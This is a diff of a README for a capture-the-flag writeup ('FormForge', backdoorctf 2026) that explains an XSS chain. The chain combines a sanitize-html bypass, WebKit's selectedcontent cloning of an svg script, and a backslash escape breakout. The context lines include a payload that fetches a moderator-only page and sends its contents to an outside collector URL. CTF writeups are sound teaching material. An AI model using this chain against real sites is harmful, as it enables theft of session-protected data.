@@ -1,5 +1,7 @@
 # FormForge
 
+> **Second writeup in this folder:** [krauq.md](krauq.md) — community writeup for the same challenge, imported from [ctf.krauq.com](https://ctf.krauq.com/backdoorctf-2026) (with local-run notes for the recreation).
+
 > **Source writeup:** [miauzxw/backdoorctf-2026](https://github.com/miauzxw/backdoorctf-2026) (external solver writeup, included for reference). Screenshots are in `img/`.
 
 
@@ -7,7 +9,7 @@
 
 flag lives on /moderator/export, readable only with the moderator cookie, and the moderator is a WebKit bot that opens my form under a strict csp. a `</style/>` slips past sanitize-html and lets raw markup through, WebKit copies the selected `<option>` into `<selectedcontent>` and that copy of an svg script runs, and telemetry.js forgets to escape the backslash, which turns `\"` into js served from `'self'`
 
-![compose ui with the payload](img/formforge/screen1.png)
+![compose ui with the payload](img/screen1.png)
 
 ## Code analysis
 
@@ -59,7 +61,7 @@ sweep(el);
 
 `svg > script` only matches a direct child, put a `<g>` in between and it stays. sweep kills `iframe,frame,object,embed,frameset,portal`, once right after the innerHTML and again from a MutationObserver. svg, math and attributes all get to #preview
 
-![sanitized markup alive in the preview](img/formforge/screen2.png)
+![sanitized markup alive in the preview](img/screen2.png)
 
 csp of /forms/:id now (app/server.js:18)
 
@@ -82,7 +84,7 @@ only `"` gets escaped, the backslash doesn't. send `\"`, it becomes `\\"`, my ba
 var __page="\\";alert(document.domain)//";
 ```
 
-![telemetry breakout](img/formforge/screen4.png)
+![telemetry breakout](img/screen4.png)
 
 last piece, the bot (bot/bot.js:6). Playwright WebKit 1.65.1, ff_mod cookie on the origin, goto /forms/<id> with `waitUntil:'commit'`, 1500 ms, close. not much time
 
@@ -92,7 +94,7 @@ i tried scripts through innerHTML first, html or svg, nested or not. nothing, no
 
 i needed the browser to create a script element by itself. the customizable select does that, the browser copies the children of the selected option into `<selectedcontent>`, and WebKit 27.2 has it. the copy of an svg script loses the fragment parser flags, it's inserted like a new node and goes fetch its href. same test with an html `<script>` in the option, nothing runs, only the svg one
 
-![selectedcontent clone in devtools](img/formforge/screen3.png)
+![selectedcontent clone in devtools](img/screen3.png)
 
 sweep doesn't care, it hunts frames and never looks at scripts, and the strip already ran on the template. the form i posted had this markup
 
@@ -108,7 +110,7 @@ fetch('/moderator/export').then(r=>r.text()).then(f=>{location='https://<collect
 
 connect-src 'self' lets the fetch go with the bot cookie, and no directive in the csp covers a top level navigation, the flag leaves in the url. 1.5 s of bot is short, one fetch and one navigation fit in it
 
-![collector hit](img/formforge/screen5.png)
+![collector hit](img/screen5.png)
 
 ## Steps to reproduce
 
